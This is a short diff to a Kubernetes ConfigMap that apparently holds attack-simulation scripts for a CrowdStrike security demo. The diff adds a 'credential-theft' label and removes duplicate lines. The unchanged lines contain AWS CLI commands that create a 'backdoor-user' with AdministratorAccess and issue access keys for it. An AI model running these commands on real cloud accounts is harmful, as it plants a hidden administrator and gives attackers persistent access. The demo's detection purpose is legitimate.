@@ -4,6 +4,7 @@ metadata:
   name: demo-attack-scripts
   labels:
     app.kubernetes.io/part-of: crowdstrike-demo
+    app.kubernetes.io/scenario: credential-theft
 data:
   startup.rc: |
     # Framework Resource Script for CrowdStrike POV Demo
@@ -50,9 +51,6 @@ data:
     # Create backdoor user
     aws iam create-user --user-name backdoor-user
     aws iam attach-user-policy --user-name backdoor-user --policy-arn arn:aws:iam::aws:policy/AdministratorAccess
-    aws iam create-access-key --user-name backdoor-user
-    aws iam create-access-key --user-name backdoor-user
-    aws iam create-access-key --user-name backdoor-user
     aws iam create-access-key --user-name backdoor-user
 
     # Initial enumeration
